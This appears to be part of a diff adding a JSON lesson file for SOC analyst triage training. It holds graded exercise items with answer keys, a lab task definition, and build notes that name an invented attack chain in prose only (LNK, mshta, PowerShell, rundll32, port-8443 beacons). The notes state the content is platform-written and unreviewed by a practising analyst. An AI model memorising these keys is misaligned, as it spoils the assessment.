+       "x": "Read the four verdicts again and write the condition each one needs.\nThen go through your evidence and write which of those conditions you can show with a row or a note.\nChoose the verdict whose condition you can fully show.\nDecide separately whether someone with more authority must act."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "Facts: the title says lsass.exe started outside System32. The event shows the path C:\\Windows\\System32\\lsass.exe, started by wininit.exe and validly signed by Microsoft. The alert's path field was empty, so the rule's second condition counted as true. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "P-1001",
+        "title": "Process named lsass.exe started outside System32",
+        "severity": "High",
+        "time": "2026-09-14T08:31:10Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "tenant": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "FP",
+       "escalate": false
+      },
+      "yes": "The event shows the real lsass.exe in System32, started by wininit.exe, so nothing started outside System32 as the title claims. The rule matched on an empty path field. What the alert says happened did not happen.",
+      "no": "Compare the alert's title with the path in the event and the rule's own condition. Does the event meet the condition the rule claims?"
+     }
+    }
+   },
+   {
+    "n": 11,
+    "kind": "multi",
+    "pts": 10,
+    "t": "Time discipline. This is the analyst's timing for ALR-3203. Tick every loop step that ran over the budget in the chapter.",
+    "o": "Every loop step that overran its budget is ticked, and no others.",
+    "help": {
+     "why": "Untimed steps let one interesting alert eat a shift while eighteen others wait.",
+     "h1": "You need the seven budgets beside the seven times.",
+     "h3": "Write the chapter's budget next to each row of the timing table, in the same units. Tick a row only where the time taken is larger than its budget. A step that finished early does not cancel one that ran over."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "The loop",
+      "find": "the Budget column"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the Time taken column"
+     }
+    ],
+    "data": [
+     {
+      "type": "table",
+      "title": "Time taken on ALR-3203",
+      "h": [
+       "Loop step",
+       "Time taken"
+      ],
+      "r": [
+       [
+        "1 Scope",
+        "0:55"
+       ],
+       [
+        "2 Corroborate",
+        "2:10"
+       ],
+       [
+        "3 Contextualise",
+        "6:40"
+       ],
+       [
+        "4 Reconstruct",
+        "2:30"
+       ],
+       [
+        "5 Decide",
+        "0:50"
+       ],
+       [
+        "6 Record",
+        "3:20"
+       ],
+       [
+        "7 Hand off",
+        "0:45"
+       ]
+      ]
+     }
+    ],
+    "opt": [
+     "1 Scope",
+     "2 Corroborate",
+     "3 Contextualise",
+     "4 Reconstruct",
+     "5 Decide",
+     "6 Record",
+     "7 Hand off"
+    ],
+    "ans": [
+     1,
+     2,
+     5
+    ],
+    "why": "The budgets are 60 s, 2 min, 2 min, 3 min, 60 s, 3 min and 60 s. Corroborate (2:10), Contextualise (6:40) and Record (3:20) went over. Contextualise is the one that eats the shift: 4:40 over on a single alert. Scope, Reconstruct, Decide and Hand off came in under. Corroborate was only ten seconds over, but over is over: the budget is the line.",
+    "how": {
+     "work": "At work, an L1 analyst does this in a shift review: holds the time spent on each step of an investigation against its budget, to see where one alert ate the minutes that others needed.",
+     "job": "Tick every loop step whose time went over its budget.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will compare the time taken on each loop step with its budget, and tick the steps that ran over.\nThe budgets are in the chapter's description of the loop, one for each step.\nAt the end you know where the time went."
+      },
+      {
+       "k": "where",
+       "x": "Read the table of the seven steps and find the `Budget` column.\nBudgets are written in seconds and minutes.",
+       "on": "reading:The loop"
+      },
+      {
+       "k": "where",
+       "x": "In the time table, each row is one loop step and the time it took, written as minutes and seconds.\nChange each to seconds before you compare.",
+       "on": "data:0"
+      },
+      {
+       "k": "example",
+       "x": "Invented: a stage has a budget of 5 minutes. One analyst took 4:50 on it and another took 5:15.\nIn seconds that is 290 and 315 against 300.\n290 is under the budget and 315 is over it."
+      },
+      {
+       "k": "you",
+       "x": "Write the budget for each step beside its time, both in seconds.\nTick a step only when its time is greater than its budget.\nA step that finished inside its budget, or exactly on it, stays unticked."
+      },
+      {
+       "k": "check",
+       "x": "The points are shared across the steps that really ran over. A tick on a step that did not run over removes one share, so ticking all seven scores nothing. The step is right only when your ticks are exactly the overrun steps."
+      }
+     ],
+     "try": {
+      "kind": "multi",
+      "q": "Practise on another team's checklist, which has its own budgets. Tick every stage that ran over its budget.",
+      "data": {
+       "type": "text",
+       "title": "Time taken, another team",
+       "md": "```\nStage     Budget  Taken\nIntake    1:30    1:15\nReview    4:00    4:20\nSign-off  2:30    2:30\nArchive   0:45    1:05\n```"
+      },
+      "opt": [
+       "Intake",
+       "Review",
+       "Sign-off",
+       "Archive"
+      ],
+      "key": [
+       1,
+       3
+      ],
+      "yes": "Review took 260 seconds against 240, and Archive took 65 against 45. Sign-off took exactly its 150 seconds, so it did not run over. Intake finished inside its budget.",
+      "no": "Change each time to seconds and compare it with that stage's budget. Over means more than the budget, not equal to it."
+     }
+    }
+   }
+  ]
+ },
+ "task": {
+  "title": "Run the seven-step loop on three Client A alerts",
+  "obj": "Three Client A alerts each have a verdict reached through the loop, with one tuning recommendation, one five-line record and a check of the time budgets.",
+  "owner": "Shift Lead",
+  "hrs": 1.75,
+  "skill": "Running a fixed triage loop on every alert: scope, corroborate, contextualise, reconstruct, decide, record, hand off.",
+  "card": {
+   "do": "You work three alerts from Client A's finance business unit one at a time. For each you take the loop steps the data calls for and give a structured verdict. You also write a tuning recommendation and a five-line record, and check one run against the budgets.",
+   "read": "The loop table and the sections for Steps 1 to 7. In the lab: the Client A analyst notes, the three alerts, their event tables and the 30-day baselines.",
+   "deliver": "Three investigation records: a verdict for each alert, one tuning recommendation and one five-line summary."
+  },
+  "subs": [
+   {
+    "code": "INV-REC",
+    "name": "Three investigation records",
+    "fmt": "Platform (automatic)"
+   },
+   {
+    "code": "TUNE-REC",
+    "name": "Tuning recommendation, ALR-3201",
+    "fmt": "Platform (automatic)"
+   },
+   {
+    "code": "FIVE-LINE",
+    "name": "Five-line record, ALR-3202",
+    "fmt": "Platform (automatic)"
+   }
+  ],
+  "krs": [
+   {
+    "t": "ALR-3201 is scoped, set against the baseline, judged and handed to tuning",
+    "steps": [
+     1,
+     2,
+     3,
+     4,
+     5
+    ]
+   },
+   {
+    "t": "ALR-3202 is reconstructed past the verdict, judged and recorded in five lines",
+    "steps": [
+     6,
+     7,
+     8
+    ]
+   },
+   {
+    "t": "ALR-3203 is corroborated and judged on what its sources can support",
+    "steps": [
+     9,
+     10
+    ]
+   },
+   {
+    "t": "One run of the loop is checked against the time budgets",
+    "steps": [
+     11
+    ]
+   }
+  ],
+  "msg": {
+   "at": 6,
+   "role": "Detection Engineer",
+   "text": "Thanks for the note on ALR-3201. I want that noise gone today. Quickest change: I exclude every event where the parent command line includes Contoso\\ReportAddin, in any folder. I have not run it against anything yet. Are you happy for me to ship it this afternoon?",
+   "opt": [
+    "Not yet. Run it over the last 30 days first, and tell me what it would have hidden as well as what it stops.",
+    "Yes, ship it. The 30-day baseline shows every hit under both paths was the add-in, so the exclusion is safe.",
+    "Please leave the rule alone. I would sooner close these by hand each morning than risk a hole in it."
+   ],
+   "ans": 0,
+   "why": "A tuning recommendation carries what it proposes and what that proposal would have missed historically. Untested tuning suggestions are how detection coverage quietly dies, and a rule left noisy is no answer either.",
+   "reasons": [
+    "The engineer replays the change, sees what it silences and what it would hide, and ships a filter that is named and specific.",
+    "The change ships untested and wider than the approved add-in. Nobody knows what else it hides, and the rule is now blind to anything placed in a folder with that name.",
+    "The rule keeps firing on approved work every month-end. Sooner or later a tired analyst closes one unread, or the rule is switched off."
+   ],
+   "ref": "Step 7 · Hand off"
+  },
+  "converted": true
+ },
+ "written": [
+  "Alert queue of 3 for Lab 2.1 (ALR-3201 benign true positive, ALR-3202 true positive, ALR-3203 indeterminate): the chapter says 'three alerts from the provided queue' but supplies none. Tenant client-a (finance BU), UTC+3, the Excel/PowerShell rule, filter_known_addins and the Contoso ReportAddin come from the chapter; hosts, users, PIDs, times and the 198.51.100.x addresses are invented. None repeats FIN-WS-0447.",
+  "Client A analyst notes: written so the learner can contextualise and name an authorisation. CHG-6130 (ReportAddin 3.2 moves to Program Files (x86), signed by Contoso Ltd) builds on the Sigma rule's filter_known_addins path in the chapter; the fin-fs-01 auditing gap and unreliable Sysmon are written to make ALR-3203 genuinely indeterminate.",
+  "ALR-3201 evidence, population baseline and decoded command: the -enc payload is a real UTF-16LE base64 of a harmless signed export script, produced for the platform; the 41 / 38 host counts are invented.",
+  "ALR-3202 timeline (LNK download, mshta, PowerShell, sync.dll via rundll32, 8443 beacons, SyncHelper scheduled task): written to follow the chapter's delivery, execution, network, persistence shape with a different technique chain from the winword case.",
+  "ALR-3203 Sysmon gap, quiet proxy and the three July baseline rows: written so corroboration is silent, as the chapter's silent-source row describes.",
+  "The source's task 4 (a peer reads your Step 6 record) cannot run on the page; step 8 is a Step 6 five-line summary written alone and compared with a model answer. The source's timing of each step by the platform is replaced by step 11, where the learner checks a supplied set of step timings against the chapter budgets.",
+  "Step 5 is the benign true positive's tuning recommendation, including what the tuning would have missed (source task 3). The source asks for a confidence level and the evidence that would change your mind for each verdict; the platform has no confidence field, so the 'would change' evidence is given in each step's explanation after answering.",
+  "The chapter header names no week or mentor; the week is taken from the programme table (C02 in weeks 1-2, put in week 2); tenant, mentor and attack are left out as the contract says.",
+  "Desk build (15 Dec 2026): step 1 changed from read-and-tick to a five-box fill on the Client A notes (4 points, taken from the five-line record, step 8, now 11; rubric 40/29/21/10). Client A notes, every copy: 'Macros from any other location are not approved' reworded to 'Encoded PowerShell from any other location is not approved', and a refresh.bat bullet added (known to client IT, used in working hours, no change record, contents never reviewed), because the old line made ALR-3203 arguable as a true positive. Step 3 and step 9: the three wrong options rewritten as misreadings of the tables (new is not rare, common is not a false positive, a quiet old path is not a removal; silence read as absence, a matching parent read as confirmation, a gap read as contradiction). Steps 5 and 8: the instruction now asks for everything the check looks for (change record, folder, safeguard; host, user, first containment action) and the accepted phrases are wider. Steps 1, 2 and 6: wider accepted spellings; step 6's second box is labelled from the Image column. A 'Show me how' guide on every step.",
+  "22 Dec 2026, step guides batch 4: every step has a job, cards as points and a practice item (how.try) on other material (another client's notes, alert and baseline, a script-host timeline with a service created, a new-administrator alert, a nightly backup alert, a lsass.exe rule misfire, a clock-offset corroboration, sample sentences on why a rule was right to fire and on opening a summary, and another analyst's loop timing). Examples apply the loop only to other material. No question, option, key or points changed. Written by the platform; not reviewed by a practising SOC analyst.",
+  "22 Dec 2026, step guides batch 4, round 1 verifier fixes: practice items rebuilt for steps 1, 3, 5, 8 and 11, steps 4, 7 and 10 restated with the facts in q, examples changed for steps 5, 6, 7, 8, 9, 10 and 11, step 1's change number kept to one place. No question, option, key or points changed.",
+  "22 Dec 2026, step guides batch 4, round 2 verifier fixes: step 1 example and practice built on other bullets and a different trap (a range of times) and the cards no longer name the date trap; step 3 example and practice show a falling count and a small group, and the card no longer warns about totals; step 4 practice is a bulk download by a person on leave (no later step uses it); step 5 example shows the four parts as a layout only and the practice judges the cost line; step 6 practice puts a WMI subscription before any file or beacon on another port; step 9 example time changed and the practice corroborates a share access; step 10 where card has points; wrong options in the picks of steps 3, 5, 8 and 9 match the right one in length and the right option moves. No question, option, key or points changed.",
+  "23 Dec 2026, step guides batch 4, final pass on V1-C02: specialist errors fixed (Sysmon event 5 had no exit code, now Security 4689 with an exit status; the three beacons now use three source ports; 'Dwell' is now 'Duration'; the Sigma note now says a contains list matches any one flag). Open verifier findings fixed: where cards on steps 3, 6, 9 and 10 name the section and no longer point at the paragraph, list item or row that holds the answer; the step 5 card about the three notes no longer claims they are the facts to quote; practices rebuilt for steps 3, 4, 5, 7, 8 and 9 so none copies the step's options, verdict or cause, and no two steps share a case. Step 5 and 8 check cards no longer list the facts the check looks for. Reading finds in the source lists made neutral on steps 3 to 10. No question, option, key, points, step id or order changed. Written by the platform; not reviewed by a practising SOC analyst.",
+  "23 Dec 2026, repair round on V1-C02 after a fresh read. Step 10: the instruction now says 'Your timer shows 0:00 left' instead of 'You have used your budget', and the hint no longer names the local-hour and no-auditing reasons; it asks the learner to say, for each source, what it shows and what it cannot show. Step 4: the Security 4689 row now reads only 'exit status 0x0', and a separate row records an empty Sysmon search for network connections by that process, so the network fact is evidence and not a conclusion in a process-end row. Practices: step 5's right option now pins the file by checksum and folder (not path alone) and the wrong options match its length; step 8's wrong options carry names and times that are wrong or swapped against the log line now given in the question; step 3's wrong options are plain restatements with a wrong number, a wrong count or a wrong date range. No question, key, option, points or step order of any step changed.",
+  "23 Dec 2026, typed search (docs/TASKS.md section 8), written by the platform and not reviewed by a practising SOC analyst. Step 6 changed from two fill boxes (the time and the image of the persistence event) to a search the learner types and runs: same step number, same 7 points, same event as the answer (schtasks.exe at 01:48:20). It is now all or nothing, where the two boxes earned half each. New evidence for step 6 only: the host's Sysmon events for 01:30-01:50Z, 36 rows, which are the eleven events of the chain unchanged plus 25 invented background rows (Windows Update to an internal WSUS server, Defender cache files, OneDrive, the user's browser, the search indexer, and an inventory agent that runs schtasks /query and reg query on the Run key). Three of them are there to be told apart from the answer: schtasks /query, the reg query, and the console window of the schtasks process. Steps 7 and 8 keep the eleven-row table. Guide and practice item rewritten for a typed search, on a Notepad example and a Run-key practice."
+ ]
+}
